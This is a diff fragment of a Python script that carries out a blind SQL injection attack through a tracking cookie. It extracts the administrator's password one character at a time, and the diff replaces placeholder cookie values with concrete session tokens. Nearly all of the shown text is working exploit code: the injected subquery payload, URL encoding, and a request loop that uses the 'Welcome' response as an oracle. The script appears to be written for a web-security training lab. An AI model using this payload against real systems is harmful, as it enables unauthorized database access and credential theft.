@@ -13,7 +13,7 @@ def sqli_password(url):
         for j in range(32, 127):
             sqli_payload = "' and (select ascii(substring(password, %s, 1)) from users where username='administrator')='%s'-- -" % (i, j)
             sqli_payload_encoded = urllib.parse.quote(sqli_payload)
-            cookie = {'TrackingId' : 'your_tracking_id' + sqli_payload_encoded, 'session' : 'your_session_id'}
+            cookie = {'TrackingId' : '20fV4X5xEiN3OATw' + sqli_payload_encoded, 'session' : 'ayHvAyr41jdujI9o9IThY1qxR6dISt2x'}
             r = requests.get(url, cookies=cookie, verify=False, proxies=proxies)
             if "Welcome" not in r.text:
                 sys.stdout.write('\r' + password_extracted + chr(j))
